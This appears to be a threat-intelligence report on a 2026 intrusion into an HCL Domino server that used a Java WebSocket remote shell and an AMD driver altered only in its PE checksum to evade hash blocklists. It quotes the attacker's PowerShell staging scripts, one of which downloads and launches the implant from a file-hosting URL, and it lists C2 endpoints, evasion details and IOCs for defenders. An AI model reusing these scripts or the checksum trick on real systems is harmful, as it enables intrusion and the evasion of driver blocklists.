@@ -1,0 +1,130 @@
+2026-12-21 (Monday): Custom Domino Implant, Commodity Cheat-Scene Driver: A Checksum-Only Mutation of a Signed Driver
+
+AUTHORS:
+
+- Anikait Panigrahi, Saide Sheikh, Joseph Ganter
+
+NOTES:
+- Observed a signed AMD driver (AmdTools64.sys 1.7.16.218) modified in one place only: the 4-byte PE checksum field. Because the checksum is excluded from Authenticode hashing, the file retains its valid Microsoft signature and original Authentihash while changing its SHA-256 hash—bypassing SHA-256 blocklists.
+- The original driver has a valid checksum; the two mutated signed copies do not. The copy used in this intrusion has ASCII "ABCD" written into the checksum field. Four files share this Authentihash on VirusTotal, with the earliest mutated copy submitted on 2026-10-26, about six weeks before the observed intrusion.
+- On 2026-12-05, python.exe was utilised to create a kernel service for c:\Nu0wg2fv.sys on a Windows server. Service creation was attempted.
+- The intrusion used a custom front end. The HCL Domino HTTP worker (nhttp.exe) spawned cmd.exe and PowerShell twice, five minutes apart. Both scripts locate the Domino directory via a wildcard process lookup (gps -name 'nse*r'). The first ran a pre-existing JAR in the Domino JVM folder; the second downloaded a custom Java WebSocket remote shell masquerading as commons-codec-ext-1.15.jar, communicating with a CloudFront-lookalike domain registered and moved to Cloudflare the same day the JAR was built (2026-11-29). About three minutes after the shell launched, python.exe attempted to load the driver.
+- Infrastructure leads: the C2 zone uses Cloudflare name servers linda.ns.cloudflare.com and mario.ns.cloudflare.com, and its naming uses numeric counters (cluster145, pool9) that suggest sibling infrastructure (aw-res-pool*, cloudfront-*-cluster*). The C2 domain, the JAR, and three Vanta loaders were all created on 2026-11-29.
+- The same driver family is bundled by game-cheat tooling—the Unbound hardware-ID spoofer, three Vanta kernel loaders, and a .NET collector posing as an NVIDIA diagnostic tool (NvidiaSystemReport). The only link is the shared driver; the operator likely pulled a driver already circulating in that ecosystem. The back end is a commodity.
+- NvidiaSystemReport embeds the unmodified AmdTools64.sys and a second AMD driver, installs AmdTools64 via SetupAPI, and exfiltrates encrypted hardware data. It also contains three embedded C2/infrastructure IPs residing in a single hosting range referenced by VirusTotal appearances.
+
+DETAILS:
+- Hash-mutated driver (c:\Nu0wg2fv.sys):
+  -- Copy of AmdTools64.sys, file version 1.7.16.218 (internal name AMDToolsDriver, PDB path C:\Projects\AMDToolsDriver\src\AMD Special Tools Driver\x64\Release\amdtools64.pdb, compiled 2020-05-27). Signed by Microsoft Windows Hardware Compatibility Publisher on 2020-05-27. The original is listed in LOLDrivers (entry 1bab0fae-7908-4fae-9db7-73562c7d92cd, SHA-256 eee1fb0995f1916820e25d6b4ee03ed7276ab66894f9654d30e6c33e759a0011).
+  -- Byte comparison between the observed file (4eb2a328bbcdcba9c34478b888b9e7b10e8313ca7bb816ed716b0ee33d23ebe7) and the original shows only the 4-byte PE checksum field (file offset 0x140) differs: 0x00019D62 (valid) in the original vs. 0x44434241 (ASCII "ABCD", invalid) in the observed copy. Code, headers, sections, and signature bytes are identical. A second signed copy (bdd32639b270383821fff606b4e5398f0ea09c0e5bd623b8a858693c4ac26c69) also differs only at offset 0x140 (0xDA68DA4E, invalid).
+  -- An unsigned copy (e4b417e4e725954802104e3ebdd0893b57939c3514d90f24cf61b4e7de4eecdb) is the original with the trailing 8,608-byte signature stripped and the checksum unchanged.
+  -- Four files share the Authentihash on VirusTotal: the original (first seen 2020-11-24), the unsigned copy (2026-10-26), the observed signed copy (2026-10-29), and the second signed copy (2026-11-18). All three mutated copies had 0 detections on 2026-12-11. Because the imphash is shared with legitimate AMD amdtools64ICD.sys, pivot on Authentihash rather than imphash.
+  -- VirusTotal lists Nu0wg2fv.sys as a filename for the observed hash, with all submissions predating the intrusion (2026-10-29 to 2026-11-11).
+  -- Capabilities (identical across all copies): 30+ IOCTL handlers exposing read/write access to MSRs, control registers CR0-CR8, debug registers DR0-DR7, I/O ports, PCI configuration space, and physical memory (mapped into the caller's address space via MmMapIoSpace and an MDL). Device access is restricted to SYSTEM and Administrators (SDDL D:P(A;;GA;;;SY)(A;;GA;;;BA)), which did not stop this intrusion because it ran as SYSTEM.
+  -- Persistent static artifacts across all copies: device interface GUID {1232175B-1C34-41FD-B101-342D47B828AC}, the SDDL string above, version IOCTL 0xFFF02800 (returns 0x10710DA), pool tags XTCG and ADIO, and strings TscDriftThread, AdjustCoreTSC, SyncCoreToNb, SyncNbToNb, and RegisterTscDrift.
+- Custom front end:
+  -- Staging scripts (identical structure and variable names across both runs):
+  --- Script A: Uses PowerShell with the -c argument for the fofllowing:
+      "$znaj=Split-Path (gps -name 'nse*r').Path;
+       $hhnq=$znaj+'\jvm\bin'; 
+       $khnm=$hhnq+'\javaw.exe';
+       $yhnn=$hhnq+'\jackson-databind.jar';
+       saps $khnm ('-jar',([char]34+$yhnn+[char]34)) -WorkingDirectory $hhnq;"
+  --- Script B sets $yhnn to $hhnq+'\commons-codec-ext-1.15.jar' and adds: $hfwh='hxxps://f005[backblazeb2[.]com/file/store-dc1fe0cc/commons-codec-ext-1.15.zip'; [Net.ServicePointManager]::SecurityProtocol=3072; iwr $hfwh -OutFile $yhnn;
+  --- Locating the Domino directory via nse*r and executing through Domino's bundled javaw.exe indicates tailored knowledge of the Domino layout.
+  -- Java implant (commons-codec-ext-1.15.jar, 5.3 MiB / 5.58 MB, Main-Class org.j.T):
+  --- 2,197 entries; bundles pty4j, nv-websocket-client, Gson, JNA, purejavacomm, and SLF4J. Custom classes org.j.T (entry), q (C2 agent), J (PTY manager), and I (constants) use per-class XOR string encryption and carry a Zelix KlassMaster (ZKM27) marker. Built with Maven JAR Plugin 3.3.0 for JDK 1.8. Not present on VirusTotal.
+  --- Exits with "Windows is required" if os.name does not contain "win". Redirects stdout/stderr to a null stream, registers a shutdown hook, and enters a reconnect loop.
+  --- C2: wss://cloudfront-usgbmx-cluster145[.]aw-res-pool9[.]com:443/agent/ws (20 s connect timeout, 30 s socket timeout, 10 s ping interval, 2 s reconnect delay). Uses a permissive TLS trust manager that accepts all certificates and disables hostname verification.
+  --- Sends a JSON hello containing NT domain, hostname (COMPUTERNAME, fallback HOSTNAME, fallback "unknown"), OS name, and Java version. Upon hello_ok, spawns cmd.exe via pty4j (120 x 30; WinPTY via winpty-agent.exe on this host, ConPTY on newer Windows builds) and relays Base64-encoded I/O. Client-to-server messages: hello, terminal_started, output, terminal_exit, error. Server-to-client: hello_ok, input, resize, protocol_error. Terminal bounds: 20-500 columns, 5-200 rows.
+  --- Worker threads are named pty-input-writer and pty-supervisor. When the 128-item input queue fills, it returns: "Terminal input is blocked; the last input was not accepted."
+  -- C2 infrastructure:
+  --- aw-res-pool9[.]com was registered on 2026-11-29 at 07:58 UTC (Porkbun) and moved to Cloudflare 23 minutes later (08:21 UTC) on name servers linda.ns.cloudflare.com and mario.ns.cloudflare.com. JAR entry timestamps are from the same day (11:31 UTC).
+  --- Name server pivot: Cloudflare typically assigns the same NS pair to zones under one account, though pairs are assigned per zone and can vary (e.g., prior account history or Enterprise plans). Zones sharing linda and mario need a corroborating signal (registrar, registration date, or naming pattern).
+  --- Naming pivot: numeric counters (cluster145, pool9) point to potential sibling domains matching aw-res-pool* or cloudfront-*-cluster*.
+  --- Build-date overlap: the C2 domain (07:58 UTC), JAR entries (11:31 UTC), and three Vanta loaders (16:45, 19:31, and 23:58 UTC) were all created on 2026-11-29; this may be coincidental.
+  --- The C2 subdomain resolved to Cloudflare IPs 104.21.85.167 and 172.67.207.168 (TTL 300; shared infrastructure, not listed as IOCs) and returned Cloudflare 521 (origin down) on 2026-12-11. The subdomain mimics CloudFront but has no relation to Amazon.
+- Commodity driver ecosystem (shared driver only; no operator link established):
+  -- VirusTotal links the unsigned driver copy (e4b417e4e725954802104e3ebdd0893b57939c3514d90f24cf61b4e7de4eecdb) as a payload of five executables—game-cheat tools and one collector. None of these tools were observed on the victim host, and VirusTotal shows no parent files for the two signed mutated copies.
+  -- Vanta (three loaders: 2fb3ed4a270ee7ad459f0fc0609a137afe51d55cf340460b2acd77e6f699fa3d, 63b6c5e833f8b3e48ec2efb098da883080530c2070f16c8c93ec3230b0538bd2, bb9310742306593473c838929589d3a241c64cec3270f3c864543259c8c8360f): kernel loader / game-cheat framework compiled 2026-11-29 (16:45, 19:31, 23:58 UTC) and submitted 2026-11-29 to 2026-11-30. Drops and loads AmdTools64.sys and BiosToolCommonDriver.sys via NtLoadDriver, hooks NtAddAtom to map an unsigned driver (VantaDrv.sys) into kernel memory, and clears PiDDBCacheTable, MmUnloadedDrivers, and g_KernelHashBucketList to bypass anti-cheat (EasyAntiCheat referenced). Contacts api.pulsestat[.]bond (registered 2026-10-11, NameCheap) for licensing, heartbeats, and offsets. Contains VANTA_API and CLI flags --map-only, --auth-test, --sweep-only, --no-update, and --update-only.
+  -- Unbound (be627f3a36c24671c73501625fd20ec3fa8abaf9b64e1e8297201f95741bf0be): C++ hardware-ID spoofer (PDB: D:\Spoofer\Temporay Spoofer\Unbound\build\Release\LazyUI.pdb) with packed wrapper LazyUI.exe (b04f1f4199b46dad2bb8ee95686c4c5fe22325a925f17e3ea0166a00b3482c95), both built 2026-10-28 19:09 UTC (31/66 detections on payload; some vendors label it Whisperer). Embeds 14 vulnerable signed drivers (including AmdTools64, cpuz, SIV, ASUS AsUpIO, ALSysIO, atillk64, AsrDrv). Loads a driver via CreateServiceW/StartServiceW (fallback NtLoadDriver) using SeLoadDriverPrivilege, modifies disk serials, SMBIOS fields, GPU UUIDs, and TPM endorsement keys in physical memory, and clears PiDDB cache, MmUnloadedDrivers, anti-cheat services, and Prefetch files. Checks subscriptions at lazyauth[.]onrender[.]com (/api/client/v1/init, /api/client/v1/call) and posts to a Discord webhook (username Unbound, multipart boundary ----UnboundBoundary7MA4YWxkTrZu0gW). References environment variable MPP_SCAN_LIMIT_MB. A second build (f5ace00da3f43aa12e2fe7f1b6249a8b91f653c634fea4b0d4097b8c4a7256d5, 24/70 detections on 2026-12-15; unpacked payload 25/69 on 2026-12-17) uses the same license server.
+  -- NvidiaSystemReport (14f5761a111fd5a85aa50075362cf9f33853a9a7cd753ae7cbf6e05450dc385d): .NET collector posing as an NVIDIA diagnostic tool, compiled 2026-10-22 (6/68 detections). Embeds the unmodified AmdTools64.sys and a second AMD driver (77,240 bytes, built 2022-06-22, SHA-256 891007bc9f3b55ae168fa60ccbb831ccdb5dce4da4a591d000806d5a2c6115c3) with INF/catalog files. Installs AmdTools64 (hardware ID *AMDTOOLSDEV, both from the vendor INF) via SetupAPI, reads physical memory, enumerates PCI device addresses and page directory base values, and exfiltrates compressed, RSA/AES-encrypted data. Holds three embedded IPs (23.133.2.1, 23.133.2.2, 23.133.2.3; HostUS AS7489) referenced by ~200 VT files (including GoW3Jacinto_Launcher.dll); their role is unknown and they are not listed as IOCs.
+  -- Because this driver is widely used in cheat tooling, seeing an AmdTools64 service alone does not indicate this intrusion. Here, the context was decisive: python.exe creating a service from the root of C:\ as SYSTEM.
+- Intrusion timeline (UTC, 2026-12-05):
+  -- 04:57:06: nhttp.exe spawns cmd.exe /c start powershell (Script A), which runs javaw.exe -jar on jackson-databind.jar in the Domino jvm\bin folder. No child processes or network activity observed; file was not recovered.
+  -- 05:02:30: nhttp.exe spawns cmd.exe and PowerShell again (Script B), enabling TLS 1.2, downloading commons-codec-ext-1.15.zip via iwr, saving it as commons-codec-ext-1.15.jar in jvm\bin, and launching it with javaw.exe -jar.
+  -- 05:02:47: Firewall logs a TLS session to Cloudflare lasting until 05:06:40 (2.8 MB outbound, 128 KB inbound; payload unknown).
+  -- 05:02:48: javaw.exe resolves the C2 subdomain to two Cloudflare IPs (1-2 s clock skew between firewall and endpoint logs accounts for the 05:02:47 start).
+  -- 05:02:49: The implant extracts winpty-agent.exe to C:\Windows\TEMP\pty4j-win-x86-64-<random>\ and spawns an interactive cmd.exe.
+  -- 05:03:20–05:05:50: The operator runs quser, then powershell, which resolves www.python.org and pulls ~13 MB from Fastly. python.exe then executes from C:\ProgramData\python\ (first python.exe execution on the host in 14 days).
+  -- 05:06:08: python.exe attempts to create a kernel driver service for c:\Nu0wg2fv.sys;
+  -- No persistence (scheduled tasks, services, Run keys, new accounts) or new internal connections (SMB, RPC, WinRM, RDP, SSH) were observed in the hours afterward.
+- Hunting ideas:
+  -- Web server workers (nhttp.exe, w3wp.exe, httpd, tomcat) spawning cmd.exe, powershell.exe, or javaw.exe.
+  -- PowerShell resolving an application directory via wildcard process lookup (gps -name 'xx*x') and launching javaw.exe -jar from it.
+  -- javaw.exe or java.exe executing an unexpected or newly dropped JAR from a product's jvm\bin directory.
+  -- javaw.exe or java.exe dropping winpty-agent.exe into a temp pty4j-win-x86-64-* directory or spawning an interactive cmd.exe. Both winpty-agent.exe (JetBrains-signed) and python.exe (Python Software Foundation-signed) are legitimate binaries, so hunt on path, parent process, and command line (winpty-agent.exe \\.\pipe\winpty-control-<id> 0 1 120 30) rather than hash or signature.
+  -- Server JVMs opening outbound WebSocket connections (TCP/443) to newly registered domains, especially CDN-lookalike subdomains on low-reputation parent domains.
+  -- Kernel driver services created from a drive root (c:\<8 random chars>.sys), or signed drivers with a novel SHA-256 whose Authentihash matches a known vulnerable driver. Block by Authentihash, not only SHA-256.
+  -- Drivers containing device interface GUID {1232175B-1C34-41FD-B101-342D47B828AC} alongside TscDriftThread and RegisterTscDrift regardless of hash, or signed drivers with an invalid PE checksum field (e.g., 41 42 43 44).
+  -- Do not block backblazeb2.com; hunt for .zip downloads written to disk as .jar.
+
+INDICATORS:
+
+Domains:
+
+- aw-res-pool9[.]com - C2 parent domain, registered 2026-11-29
+- cloudfront-usgbmx-cluster145.aw-res-pool9[.]com - C2 host name used by the Java implant
+
+URLs:
+
+- wss[:]//cloudfront-usgbmx-cluster145.aw-res-pool9[.]com:443/agent/ws - hard-coded WebSocket C2 endpoint
+- hxxps[:]//f005.backblazeb2[.]com/file/store-dc1fe0cc/commons-codec-ext-1.15.zip - staging location of the Java implant (legitimate service; do not block parent domain)
+
+Payloads (SHA-256 hashes):
+
+- 7952da743b84edaeb7e87ac57a8d0d01697f0ac660b86dd4f54fcdf57bf7e62c - commons-codec-ext-1.15.jar, Java WebSocket PTY remote shell
+- 4eb2a328bbcdcba9c34478b888b9e7b10e8313ca7bb816ed716b0ee33d23ebe7 - hash-mutated AmdTools64.sys (checksum field changed), signed, used in this intrusion (c:\Nu0wg2fv.sys)
+- bdd32639b270383821fff606b4e5398f0ea09c0e5bd623b8a858693c4ac26c69 - hash-mutated AmdTools64.sys (checksum field changed), signed, same Authentihash, first seen 2026-11-18
+- e4b417e4e725954802104e3ebdd0893b57939c3514d90f24cf61b4e7de4eecdb - AmdTools64.sys with 8,608-byte signature stripped, same Authentihash, first seen 2026-10-26
+
+Other information:
+
+- 6d450227f24c6f9025655c21fe63623cbf8dae6a86a30ad212208de1530c910f - Authentihash shared by original AmdTools64.sys and all three mutated copies
+- {1232175B-1C34-41FD-B101-342D47B828AC} - device interface GUID of the AmdTools64 driver family
+- be627f3a36c24671c73501625fd20ec3fa8abaf9b64e1e8297201f95741bf0be - Unbound hardware-ID spoofer carrying the unsigned driver copy
+- b04f1f4199b46dad2bb8ee95686c4c5fe22325a925f17e3ea0166a00b3482c95 - LazyUI.exe, packed wrapper for Unbound
+- f5ace00da3f43aa12e2fe7f1b6249a8b91f653c634fea4b0d4097b8c4a7256d5 - second Unbound build (LazyUI wrapper) using the same license server
+- 14f5761a111fd5a85aa50075362cf9f33853a9a7cd753ae7cbf6e05450dc385d - NvidiaSystemReport .NET collector embedding the original driver
+- 2fb3ed4a270ee7ad459f0fc0609a137afe51d55cf340460b2acd77e6f699fa3d - Vanta kernel loader carrying the unsigned driver copy
+- 63b6c5e833f8b3e48ec2efb098da883080530c2070f16c8c93ec3230b0538bd2 - Vanta kernel loader carrying the unsigned driver copy
+- bb9310742306593473c838929589d3a241c64cec3270f3c864543259c8c8360f - Vanta kernel loader carrying the unsigned driver copy
+- api.pulsestat[.]bond - Vanta loader license and update server
+- lazyauth.onrender[.]com - Unbound license server
+- c:\Nu0wg2fv.sys - driver path in the attempted service creation
+- C:\Windows\TEMP\pty4j-win-x86-64-<random>\winpty-agent.exe - pty4j helper extracted by the implant
+- <Domino folder>\jvm\bin\commons-codec-ext-1.15.jar - path where PowerShell saved the implant
+
+Additional Related Samples
+
+SHA-256 Hashes
+
+- 06bffe7ae1021be0a1e20d3d3442eafcd5b2598eff5826adb6bdcaebb1d04f7b - slf4j_g.zip (slf4j_g.jar)
+- 1cd0ac2d5fa5d7815ffb99209d0741174c4bcbeac62f187bf4e0f2affd4d8935 - Jackson-databind.jar
+- 224f5a7b1e17582cd442f148ff49a2bfb783643566394b4a4051ad8011c51bd6 - std_logger.zip (std_logger.jar)
+- 4b9993c93417c599f8cc66e13ea8c6540c3b6198cb8b8836224ee07cb4359b32 - logdep.zip (logdep.jar)
+
+Collection URLs:
+
+- hxxps[:]//f005.backblazeb2[.]com/file/share-fileserver/slf4j_g.zip
+- hxxps[:]//f005.backblazeb2[.]com/file/store-dc1fe0cc/std_logger.zip
+- hxxps[:]//f005.backblazeb2[.]com/file/store-dc1fe0cc/logdep.zip
+
+C2 Domains:
+
+- d39f8a7b2c1e-cloudfront-usgbes-cluster9.prodcluster-086-1-06[.]com
+- onedsrds-colprodcluster18-centralgb.prod-cluster-0001-0203[.]com
+- onedrprod1-azure-rep-dfc15sccv5600.updates-responses-services-notifications-telemetry-reports[.]com
+
+REFERENCES:
+- https://www.loldrivers.io/drivers/1bab0fae-7908-4fae-9db7-73562c7d92cd/
